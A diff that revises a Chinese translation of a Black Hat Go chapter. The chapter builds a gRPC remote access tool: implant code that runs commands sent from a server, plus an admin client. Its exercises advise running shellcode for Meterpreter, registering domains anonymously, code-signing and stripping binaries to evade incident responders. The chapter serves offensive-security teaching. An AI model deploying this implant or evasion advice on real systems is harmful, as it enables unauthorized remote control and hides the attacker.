+	for { ❹
 		var req = new(grpcapi.Empty)
-		cmd, err := client.FetchCommand(ctx, req) y
+		cmd, err := client.FetchCommand(ctx, req) ❺
 		if err != nil {
 			log.Fatal(err)
 		}
 		if cmd.In == "" {
 			// No work
-			time.Sleep(3*time.Second)
+			time.Sleep(3 * time.Second)
 			continue
 		}
 
-		tokens := strings.Split(cmd.In, " ") z
+		tokens := strings.Split(cmd.In, " ") ❻
 		var c *exec.Cmd
 		if len(tokens) == 1 {
 			c = exec.Command(tokens[0])
 		} else {
 			c = exec.Command(tokens[0], tokens[1:]...)
 		}
-		buf, err := c.CombinedOutput(){
+		buf, err := c.CombinedOutput() ❼
 		if err != nil {
 			cmd.Out = err.Error()
 		}
 		cmd.Out += string(buf)
-		client.SendOutput(ctx, cmd) 
+		client.SendOutput(ctx, cmd) ❽
 	}
 }
 ```
-清单 14-4：创建植入端 (/ch-14/implant/implant.go)
 
-植入端代码只有一个 `main()` 函数。 从定义变量开始，包含一个 `grpcapi.ImplantClient` 类型。 `protoc` 命令自动地为我们创建这个类型。 该类型具有便利远程通信所需的所有RPC函数存根。 
+*清单 14-4：创建植入程序（[/ch-14/implant/implant.go](https://github.com/blackhat-go/bhg/blob/master/ch-14/implant/implant.go)）*
 
-然后通过 `grpc.Dial(target string, opts... DialOption)` 建立连接，植入服务运行在4444端口。 调用 `grpcapi.NewImplantClient(conn)` （protoc 创建的函数）时使用这个连接。 现在有了 `gRPC` 客户端，应该已经建立了与植入服务器的连接。
+植入程序的代码只有一个 `main()` 函数。我们从声明变量开始，其中包括一个 `grpcapi.ImplantClient` 类型的变量 ❶。这个类型是 `protoc` 命令自动为我们创建的，它包含了实现远程通信所需的全部 RPC 函数存根。
 
-代码继续使用无限 `for loop` 轮询植入服务器，重复地查看是否有任务需要执行。 通过调用 `client.FetchCommand(ctx, req)` 来实现，将请求的上下文和 `Empt` 传递给该函数。 幕后是，该函数连接API服务。 如果收到的响应的 `cmd.In` 字段中没有任何东西，就暂停3秒后再重试。 当收到一个工作单元时，植入服务调用 `strings.Split(cmd.In, " ")` 命令分割为单个单词和参数。 这是必要的，因为Go执行操作系统命令的的语法是 `exec.Command(name, args...)`，`name` 是指要运行的命令，`args...` 是操作系统命令用到的子命令、标记和参数的列表。 Go这样做是为了防止操作系统命令注入，但是使执行变得复杂了，因为在执行前必须将命令分割成相关的部分。 通过运行`c.CombinedOutput()` 执行命令，并收集输出。 最后，我们获取该输出并向 `client.SendOutput(ctx, cmd)` 发起 gRPC 调用，将命令及其输出发送回服务器。 
+然后，我们通过 `grpc.Dial(target string, opts... DialOption)` 与运行在 4444 端口的植入程序服务建立连接 ❷。我们把这个连接用于调用 `grpcapi.NewImplantClient(conn)` ❸（这是 `protoc` 为我们创建的函数）。现在我们有了 gRPC 客户端，它应该已经与植入程序服务建立了连接。
 
-植入程序完成了，可以通过 `go run implant/implant.go` 运行。 应该会链接到服务器。 同样，这也是虎头蛇尾，因为还没有任务要做。 只是几个正在运行的进程，建立连接但没有做任何有意义的事情。 让我们解决这个问题。
+代码接着用一个无限 `for` 循环 ❹ 轮询植入程序服务，反复检查是否有需要执行的工作。它通过调用 `client.FetchCommand(ctx, req)` 来实现，向其传入请求上下文和一个 `Empty` 结构体 ❺。在幕后，它会连接到我们的 API 服务。如果收到的响应的 `cmd.In` 字段里没有任何内容，就暂停 3 秒后重试。收到一个工作单元时，植入程序调用 `strings.Split(cmd.In, " ")` ❻，把命令拆分成单独的单词和参数。这是必要的，因为 Go 执行操作系统命令的语法是 `exec.Command(name, args...)`，其中 `name` 是要运行的命令，`args...` 是该操作系统命令用到的所有子命令、标志和参数的列表。Go 这样设计是为了防止操作系统命令注入，但它让执行变得复杂，因为必须先把命令拆分成相应的部分才能运行。我们通过运行 `c.CombinedOutput()` ❼ 来执行命令并收集输出。最后，我们取出该输出，发起 gRPC 调用 `client.SendOutput(ctx, cmd)`，把命令及其输出发送回服务端 ❽。
 
+植入程序到此就完成了，你可以通过 `go run implant/implant.go` 运行它，它应该会连接到你的服务端。同样，这会让人觉得虎头蛇尾，因为现在还没有工作要做：只有几个正在运行的进程，建立了连接，却没有做任何有意义的事。我们来解决这个问题。
 
-## 构建管理组件
+## 构建 admin 组件
 
-管理组件是RAT最后的部分。 这是实际生成工作的地方。 工作将通过我们的管理 gRPC API 发送到服务端，然后服务端将其转发给植入程序。 服务端获取植入端的输出，并将其发送会管理客户端。 清单14-5是 `client/client.go` 的代码。
+admin 组件是 RAT 的最后一部分，我们将在这里真正产生工作。工作会通过 admin gRPC API 发送给服务端，服务端再把它转发给植入程序；服务端拿到植入程序的输出后，再把它发回 admin 客户端。清单 14-5 展示了 `client/client.go` 中的代码。
 
 ```go
 func main() {
-	var
-	(
-		opts []grpc.DialOption
-		conn *grpc.ClientConn
-		err error
-		client grpcapi.AdminClient 
+	var (
+		opts   []grpc.DialOption
+		conn   *grpc.ClientConn
+		err    error
+		client grpcapi.AdminClient ❶
 	)
 
 	opts = append(opts, grpc.WithInsecure())
-	if conn, err = grpc.Dial(fmt.Sprintf("localhost:%d", 9090), opts...); err != nil { 
+	if conn, err = grpc.Dial(fmt.Sprintf("localhost:%d", 9090), opts...); err != nil { ❷
 		log.Fatal(err)
 	}
 	defer conn.Close()
-	client = grpcapi.NewAdminClient(conn) 
+	client = grpcapi.NewAdminClient(conn) ❸
+
 	var cmd = new(grpcapi.Command)
-	cmd.In = os.Args[1] 
+	cmd.In = os.Args[1] ❹
 	ctx := context.Background()
-	cmd, err = client.RunCommand(ctx, cmd) 
+	cmd, err = client.RunCommand(ctx, cmd) ❺
 	if err != nil {
 		log.Fatal(err)
 	}
-	fmt.Println(cmd.Out) 
+	fmt.Println(cmd.Out) ❻
 }
 ```
-清单 14-5：创建管理客户端 (/ch-14/client/client.go)
 
-通过定义 `grpcapi.AdminClient` 变量开始，和管理服务在9090端口建立连接，并在调用 `grpcapi.NewAdminClient(conn)` 时使用该连接创建管理gRPC客户端的实例。（记住 `grpcapi.AdminClient`类型和 `grpcapi .NewAdminClient()` 函数是由 `protoc` 创建的。）在继续之前，将这个客户端创建过程与植入代码进行比较。 注意相似之处，但也要注意类型、函数调用和端口的细微差别。
+*清单 14-5：创建 admin 客户端（[/ch-14/client/client.go](https://github.com/blackhat-go/bhg/blob/master/ch-14/client/client.go)）*
 
-假设有一个命令行参数，我们从中读取操作系统命令。 当然，如果检查是否有参数被传入话，代码会更健壮些，但对于这个例子我们并不需要担心。 将命令赋值给 `cmd.In` 。 将 `*grpcapi.Command` 的实例 `cmd` 传送给 gRPC客户端的 `RunCommand(ctx context .Context, cmd *grpcapi.Command)` 方法。 幕后是，这个命令序列化并发送到之前创建的管理服务。 收到响应后，我们期望的输出填充操作系统命令结果。 将该输出写入控制台。
+我们先定义 `grpcapi.AdminClient` 变量 ❶，与运行在 9090 端口的 admin 服务建立连接 ❷，再在调用 `grpcapi.NewAdminClient(conn)` 时使用这个连接 ❸，创建 admin gRPC 客户端的实例。（记住，`grpcapi.AdminClient` 类型和 `grpcapi.NewAdminClient()` 函数都是 `protoc` 为我们创建的。）继续之前，不妨把这个客户端的创建过程与植入程序的代码比较一下，留意它们的相似之处，也留意类型、函数调用和端口上的细微差别。
 
+假设存在命令行参数，我们就从中读取操作系统命令 ❹。当然，如果检查一下是否传入了参数，代码会更健壮，但这个例子里我们不必操心。我们把这个命令字符串赋给 `cmd.In`，再把 `cmd`（一个 `*grpcapi.Command` 实例）传给 gRPC 客户端的 `RunCommand(ctx context.Context, cmd *grpcapi.Command)` 方法 ❺。在幕后，这个命令会被序列化，并发送到我们之前创建的 admin 服务。收到响应后，我们期望输出里已经填入了操作系统命令的结果，然后把该输出写到控制台 ❻。
 
-## 运行RAT
+## 运行 RAT
 
-现在，假设服务端和植入端在运行中，可以通过 `go run client/client.go command` 来执行管理客户端。应该会在管理客户端的终端收到输出，并显示在屏幕上，如下所示：
+现在，假设服务端和植入程序都在运行，你就可以通过 `go run client/client.go command` 来执行 admin 客户端。你应该会在 admin 客户端的终端收到输出，并显示在屏幕上，如下所示：
 
-```sh
-$ go run client/client.go 'cat /etc/resolv.conf' 
+```bash
+$ go run client/client.go 'cat /etc/resolv.conf'
 domain Home
 nameserver 192.168.0.1
 nameserver 205.171.3.25
 ```
 
-就是这样——工作中的 RAT。输出展示的是远程文件的内容。运行一些其他命令以查看植入端的运行情况。
+这样就行了：一个可以工作的 RAT。输出展示的是远程文件的内容。再运行一些其他命令，看看你的植入程序如何工作。
 
+## 改进 RAT
 
+正如本章开头所说，我们有意让这个 RAT 保持小巧，功能很少。它的扩展性不好，处理错误和连接中断的方式也不优雅，还缺少许多基本功能，比如躲避检测、在网络中横向移动、提升权限等。
 
-## 优化RAT
+我们没有在示例中做这些改进，而是列出一系列你可以自己动手完成的增强项。我们会讨论其中的一些注意事项，但把每一项都留作练习。要完成这些练习，你可能需要参考本书的其他章节，深入阅读 Go 包文档，并尝试使用通道和并发。这是一个检验你的知识和技能的实战机会。去吧，年轻的学徒（Padawan），为我们争光。
 
-正如在本章开头所提到的，我们特意保持 RAT 小巧且无过多的功能。不会更好的扩展。在处理错误或连接中断时不优雅，且缺乏许多基本功能，这些功能可以逃避检测、跨网络移动、升级权限等等。
+### 加密你的通信
 
-我们没有在示例中做所有的这些改进，而是列出了一系列您可以自己进行的优化。我们讨论其中一些注意事项，但将其作为练习留给您。为了完成这些练习，您可能需要参考本书的其他章节，深入研究Go包文档，并尝试使用管道和并发。这是一个将您的知识和技能付诸实践的机会。去吧，让我们骄傲，年轻的学徒。
+所有 C2 工具都应该加密其网络流量！这对植入程序与服务端之间的通信尤其重要，因为在任何现代企业环境中，你都应该预期会遇到出站网络监控。
 
-### 加密通信
+修改你的植入程序，让这些通信使用 TLS。这需要你在客户端和服务端为 `[]grpc.DialOption` 切片设置额外的值。顺便说一句，你最好修改代码，让服务绑定到指定的网络接口，并默认监听和连接 localhost，这样可以防止未经授权的访问。
 
-所有C2实用程序都应该对其网络通信进行加密！对于植入端和服务端之间的通信尤其重要，因为在任何现代企业环境中，都应该能够发现出口网络监控。
-
-使用TLS加密通信来修改植入端。这需要在客户端和服务端的 ` []grpc.DialOption` 切片设置额外的值。在此期间，您可能应该更改代码，以便将服务绑定到定义的接口，并默认侦听并连接到 localhost。这将防止未经授权的访问。
-
-您必须考虑的一个问题是如何管理和管理植入端中的证书和密钥，特别是如果要执行基于证书的相互身份验证时。应该对它们硬编码吗？远程存储它们？在运行时使用一些魔术来确定植入端是否有权连接到服务器？
+你必须考虑的一个问题是，如何管理植入程序中的证书和密钥，尤其是在执行基于证书的双向认证时。应该把它们硬编码吗？存放在远程？还是在运行时用某种神秘手段推导出来，以判断植入程序是否有权连接你的服务端？
 
 ### 处理连接中断
 
-当我们讨论通信主题时，如果植入端无法连接到服务器，或者服务器因植入程序运行而死机，会发生什么？可能已经注意到它中断了一切——植入端挂掉。如果植入端挂掉，那么就无法访问该系统。这可能是一个相当大的问题，特别是如果最初的损害以难以复现的方式发生。
+既然谈到通信，那么如果植入程序连不上服务端，或者服务端在植入程序运行时挂了，会发生什么？你可能已经注意到，这会让一切中断：植入程序会退出。植入程序一旦退出，你就失去了对该系统的访问。这可是个不小的问题，尤其是当初始入侵的方式很难复现时。
 
-解决这个问题。给植入端加一些弹性，这样当连接丢失时，它不会立即挂掉。这可能涉及到在 `implant.go` 文件中用调用`grpc.Dial(target string, opts ...DialOption)` 替换调用 `log.Fatal(err)`  的逻辑。
+请解决这个问题。给你的植入程序增加一些韧性，让它在连接丢失时不会立刻退出。这很可能需要把 `implant.go` 文件中对 `log.Fatal(err)` 的调用，替换为再次调用 `grpc.Dial(target string, opts ...DialOption)` 的逻辑。
 
-### 注册植入端
+### 注册植入程序
 
-希望能追踪植入端。当前，管理客户端发送一个命令，期望只有一个植入程序存在。没有任何方法可以跟踪或注册植入端，更不用说向一个特定的植入端发送命令了。
+你会希望能够跟踪你的植入程序。目前，我们的 admin 客户端发送命令时，预期只存在一个植入程序。我们没有任何办法跟踪或注册植入程序，更不用说向某个特定的植入程序发送命令了。
 
-添加使植入程序在初始连接时向服务器注册自己的功能，并为管理客户端添加功能以检索已注册的植入程序列表。也许为每个植入端分配一个唯一的整数或使用 UUID（查看 https://github.com/google/uuid/*）。这将需要对管理和植入 API 进行更改，从 `implant.proto` 文件开始。向 `Implant` 服务添加 `RegisterNewImplant` RPC 方法，向 ` Admin` 服务添加 `ListRegisteredImplants ` 方法。用 `protoc` 重新编译，在 `*server/ server.go` 文件中实现相应的接口方法，并在 `client/client.go`（对于管理端）和 `implant/implant.go`（对于植入端）的逻辑中添加新的功能.。
+请添加相应功能，让植入程序在首次连接时向服务端注册自己，并让 admin 客户端能够获取已注册植入程序的列表。你可以为每个植入程序分配一个唯一的整数，也可以使用 UUID（参见 [https://github.com/google/uuid/](https://github.com/google/uuid/)）。这需要同时修改 admin API 和植入程序 API，从 `implant.proto` 文件开始：在 `Implant` 服务中添加 `RegisterNewImplant` RPC 方法，在 `Admin` 服务中添加 `ListRegisteredImplants` 方法。然后用 `protoc` 重新编译模式，在 `server/server.go` 中实现相应的接口方法，并在 `client/client.go`（admin 一侧）和 `implant/implant.go`（植入程序一侧）的逻辑中加入新功能。
 
 ### 添加数据库持久化
 
-如果完成了本节中前面的练习，就为植入端增加一些弹性，以承受连接中断并设置注册功能。 此时，您很可能在 `server/server.go` 的内存中维护已注册植入端的列表。 如果需要重新启动服务器，或者服务器死机了，该怎么办？ 植入端将继续重新连接，但当他们这样做时，服务器不知道哪些植入端已注册，因为已经失去植入端到他们的UUID的映射。 
+如果你完成了本节前面的练习，就已经让植入程序具备了抵御连接中断的韧性，并设置好了注册功能。此时，你很可能是在 `server/server.go` 的内存中维护已注册植入程序的列表。如果需要重启服务端，或者服务端挂了怎么办？你的植入程序会不断重连，但重连时，服务端并不知道哪些植入程序已经注册，因为植入程序与其 UUID 的映射已经丢失了。
 
-更新服务器代码，将此数据存储在所选的数据库中。 对于一个非常快速和简单且最少依赖的解决方案，可以考虑使用SQLite数据库。有几个Go驱动可用。我们个人使用的是 `go-sqlite3 (https://github.com/mattn/go-sqlite3/)`。
+请更新服务端代码，把这些数据存入你选择的数据库。如果想要一个相当快速、简单且依赖最少的方案，可以考虑 SQLite 数据库。有几个 Go 驱动可用，我们个人用的是 go-sqlite3（[https://github.com/mattn/go-sqlite3/](https://github.com/mattn/go-sqlite3/)）。
 
-### 支持多个植入端
+### 支持多个植入程序
 
-实际上，您可能希望支持多个植入端同时来轮询服务器请求任务。 这也让RAT更有用，因为它可以管理多个植入端，但它也需要做相当大的更改。
+实际使用中，你会希望支持多个植入程序同时轮询服务端以获取工作。这会让你的 RAT 更有用，因为它可以管理不止一个植入程序，但这同样需要相当大的改动。
 
-这是因为，当您希望在某个植入端上执行命令时，您可能希望在单个特定的植入端上执行该命令，而不是第一个向服务器轮询工作的植入端上。 您可以依靠在注册期间创建的植入 ID 来保持植入互斥，并适当地引导命令和输出。 实现此功能，以便可以明确选择运行命令的目标植入端。
+这是因为，当你想在某个植入程序上执行命令时，通常希望只在某个特定的植入程序上执行，而不是由第一个来轮询服务端的植入程序去执行。你可以依靠注册时创建的植入程序 ID，让各个植入程序互不干扰，并把命令和输出正确地分发出去。请实现这个功能，使你能够明确选择由哪个植入程序来运行命令。
 
-进一步地使逻辑复杂，需要考虑可能有多个管理操作人员同时发送命令，这在与团队一起工作时很常见。 这意味着可能将无缓冲的 `work` 和 `output` 管道转换为有缓冲的。 当有多个消息在传送时，这将有助于防止执行阻塞。 然而，要支持这种多路复用，需要实现一种机制，使请求者与其适当的响应相匹配。 例如，如果两个管理员同时向植入端发送任务，植入端会产生两个单独的响应。 如果操作员1发送 `ls` 命令，操作员2发送 `ifconfig` 命令，那么操作员1接收 `ifconfig` 命令的输出就不合适，反之亦然。
+让这套逻辑更复杂的是，你还要考虑到可能有多个 admin 操作者同时发送命令，这在团队协作时很常见。这意味着你很可能需要把 `work` 和 `output` 通道从无缓冲改成有缓冲的，以便在有多条消息在途时避免执行被阻塞。不过，要支持这种多路复用，你还需要实现一种机制，把请求者与其对应的响应匹配起来。例如，如果两个 admin 操作者同时向植入程序发送工作，植入程序会产生两个单独的响应。如果操作者 1 发送 `ls` 命令，操作者 2 发送 `ifconfig` 命令，那么操作者 1 收到 `ifconfig` 的命令输出就不合适了，反之亦然。
 
-### 植入端添加功能
+### 为植入程序添加功能
 
-我们只实现了植入端接收并允许操作系统命令的功能。 然而，其他C2软件还包含许多其他便利的功能。 例如，如果能在植入端上上传或下载文件，那就太好了。 运行原始的shellcode可能会很好，例如，如果我们想在不接触磁盘的情况下生成一个Meterpreter shell。 扩展当前功能以支持这些附加特性。
+我们的实现只期望植入程序接收并运行操作系统命令。然而，其他 C2 软件还包含许多其他便利的功能，我们也会希望拥有。例如，如果能向植入程序上传文件或从中下载文件，那就太好了。能运行原始 shellcode 也可能很不错，比如我们想在不接触磁盘的情况下派生一个 Meterpreter shell。请扩展现有功能，以支持这些附加特性。
 
-### 链接操作系统命令
+### 串联操作系统命令
 
-因为 Go 的 `os/exec` 包创建和运行命令的方式，目前无法将一个命令的输出作为输入通过管道传输到第二个命令。 例如，在我们当前的实现中不能工作：`ls -la | wc -l` 。 要解决这个问题，需要使用命令变量，它是在调用 `exec.Command()` 创建命令实例时创建的。 可以更改标准输入和输出属性以适当地重定向它们。 当与 `io.Pipe`  结合使用时，就可以强制一个命令（例如 `ls -la` ）的输出作为后续命令 ( `wc -l` ) 的输入。
+由于 Go 的 `os/exec` 包创建和运行命令的方式，目前你无法把一个命令的输出通过管道作为输入传给第二个命令。例如，`ls -la | wc -l` 在我们当前的实现中就行不通。要解决这个问题，你需要摆弄一下命令变量，它是在调用 `exec.Command()` 创建命令实例时创建的。你可以修改其标准输入和标准输出属性，对它们进行适当的重定向。与 `io.Pipe` 结合使用时，就能让一个命令（例如 `ls -la`）的输出充当后一个命令（`wc -l`）的输入。
 
-### 强化植入端的认证和实践良好的 OPSEC
+### 增强植入程序的伪装性并践行良好的 OPSEC
 
-当在本节的第一个练习中向植入端添加加密通信时，是否使用了自签名证书？ 如果是的话，传输和后端服务器可能会引起设备和检查代理的怀疑。 相反，通过使用私人或匿名的联系方式与证书颁发机构服务一起注册域名，以创建合法的证书。 此外，如果有办法这样做，请考虑获取代码签名证书来签署植入端二进制。 
+在本节第一个练习中给植入程序添加加密通信时，你用的是自签名证书吗？如果是，传输层和后端服务器可能会引起设备和检查代理（inspecting proxy）的怀疑。你可以改为使用私密或匿名的联系信息注册一个域名，再配合证书颁发机构的服务来创建合法证书。此外，如果有条件，可以考虑获取一个代码签名证书，用来为植入程序的二进制文件签名。
 
-此外，考虑修改源代码路径的命名方案。 当构建二进制文件时，该文件会含有包路径。 带有描述性的路径名可能会将相关人员引向您。 此外，在构建二进制文件时，请考虑删除调试信息。
-这有一个额外的好处，就是让二进制文件更小，更难反汇编。
-用下面的命令可以实现：
+另外，考虑修改源代码所在路径的命名方案。构建二进制文件时，文件中会包含包路径，具有描述性的路径名可能会让事件响应人员追查到你。此外，构建二进制文件时，可以考虑去掉调试信息，这样还有个额外的好处：二进制文件会更小，也更难反汇编。可以用下面的命令实现：
 
-```sh
+```bash
 $ go build -ldflags="-s -w" implant/implant.go
 ```
 
-这些标志被传递给链接器以删除调试信息并剥离二进制文件。
+这些标志会传给链接器，用来去除调试信息并精简（strip）二进制文件。
 
 ### 添加 ASCII 艺术
 
-你的实现可能是一团糟，但如果它有 ASCII 艺术，它是合法的。好吧，我们并不认真。
-但是出于某种原因，每个安全工具似乎都有 ASCII 艺术，所以也许您应该将它添加到您的工具中。 
-可以选择 Greetz。
+你的实现可能一团糟，但只要有 ASCII 艺术，它就是正牌货。好吧，我们不是认真的。不过不知为什么，每个安全工具似乎都有 ASCII 艺术，所以也许你也该给你的工具加上。问候语（greetz）可选。
 
 ## 总结
 
-Go是一种非常适合编写跨平台植入程序的语言，就像在本章中构建的RAT一样。创建植入端可能是这个项目中最难的部分，因为与为操作系统API设计的语言(如c#和Windows API)相比，使用Go与底层操作系统交互具有挑战性。此外，因为Go构建的是静态编译的二进制文件，植入端文件可能会导致较大的二进制文件，这可能会对交付增加一些限制。
+Go 是编写跨平台植入程序的绝佳语言，比如你在本章构建的 RAT。创建植入程序可能是这个项目中最困难的部分，因为与 C# 加 Windows API 这类专为操作系统 API 设计的语言相比，用 Go 与底层操作系统交互颇具挑战。此外，由于 Go 构建的是静态编译的二进制文件，植入程序的体积可能较大，这可能会给投递带来一些限制。
 
-但对于后端服务来说，没有比这更好的了。这本书的一个作者(Tom)和另一个作者(Dan)一直在打赌，如果他从使用Go转向后端服务和通用工具，他将支付1万美元。 使用本书中描述的所有技术，您应该有一个扎实的基础来开始构建一些健壮的框架和实用程序。 
+但对于后端服务，没有比 Go 更好的了。本书的一位作者（Tom）与另一位作者（Dan）有个一直在进行的赌约：如果他不再用 Go 写后端服务和通用工具，就要付 1 万美元。目前看不出他有近期转换的迹象（尽管 Elixir 看起来很酷）。运用本书介绍的所有技术，你应该已经有了扎实的基础，可以开始构建一些健壮的框架和工具了。
 
-我们希望您喜欢阅读这本书，并像我们写这本书一样参与练习。我们鼓励您继续写 Go 代码，并用本书中学到的技能构建小的工具，以提升或取代您当前的任务。然后，随着经验的积累，开始开发更大的代码库并构建一些很棒的项目。要继续提高你的技能，看看一些受欢迎的大的 Go 项目，特别是一些大型组织的项目。 观看会议演讲（如 GopherCon），这些讲座可以引导了解更先进的话题，并讨论陷阱和增强编程的方法。 最重要的是，玩得开心——如果你做了一些巧妙的东西，告诉我们吧！以后见。
+我们希望你喜欢阅读本书，并像我们写作时一样乐在练习之中。我们鼓励你继续编写 Go 代码，用从本书学到的技能构建小工具，来增强或取代你当前的工作任务。随着经验的积累，再着手更大的代码库，构建一些出色的项目。想继续提升技能，可以看看一些流行的大型 Go 项目，尤其是大型组织的项目。观看 GopherCon 等会议的演讲，它们能带你了解更高级的主题，并讨论编程中的陷阱和改进方法。最重要的是，玩得开心。如果你做出了什么巧妙的东西，告诉我们吧！回头见。
